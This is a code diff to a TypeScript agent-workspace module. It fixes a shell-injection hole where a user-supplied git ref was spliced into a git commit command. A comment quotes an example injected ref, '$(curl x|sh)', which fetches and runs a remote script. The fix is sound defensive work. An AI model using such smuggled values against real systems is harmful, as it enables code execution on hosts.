@@ -2,6 +2,7 @@ import { readdirSync, readFileSync, statSync } from "node:fs";
 import { join, relative, sep } from "node:path";
 import { looksBinary, Workspace } from "./workspace";
 import { runShell } from "./shell";
+import { gitCommand } from "./git";
 import type { RunResult } from "./orchestrator";
 
 // Running the agent against a repository somebody already has.
@@ -63,14 +64,33 @@ export function materialise(files: Record<string, string>, root: string): Materi
  * that cannot push is a workspace that cannot push by accident.
  */
 export async function initLocalRepo(root: string, ref: string): Promise<boolean> {
+  // `ref` comes from a request body or a branch name somebody chose. It was
+  // spliced into this shell line inside JSON.stringify's double quotes, where
+  // $(...) and backticks still expand: a ref of "$(curl x|sh)" ran on the host
+  // before any sandbox existed. Single-quoted now, and reduced to the
+  // characters a git ref can contain, so neither layer alone is load-bearing.
+  const message = `base: ${safeRefLabel(ref)}`;
   const result = await runShell(
-    "git init -q && git add -A && " +
-      "git -c user.name='DevStation agent' -c user.email='agent@devstation.online' " +
-      `commit -q -m ${JSON.stringify(`base: ${ref}`)} --allow-empty`,
+    `${gitCommand("init -q")} && ${gitCommand("add -A")} && ` +
+      gitCommand(
+        "-c user.name='DevStation agent' -c user.email='agent@devstation.online' " +
+          `commit -q --no-verify -m ${singleQuote(message)} --allow-empty`,
+      ),
     { cwd: root, timeoutMs: 120_000 },
   );
   return result.ok;
 }
+
+function singleQuote(value: string): string {
+  return `'${value.replace(/'/g, `'\\''`)}'`;
+}
+
+/** A ref as it may appear in a commit message: git's own ref characters only. */
+export function safeRefLabel(ref: string): string {
+  return String(ref ?? "").replace(/[^A-Za-z0-9._/@+-]/g, "_").slice(0, 200) || "HEAD";
+}
+
+export { isValidRefName } from "./git-ops";
 
 /** Every text file in the workspace, as a map, ready to compare against what
  *  went in. Read from disk rather than from what the agent said it wrote: a
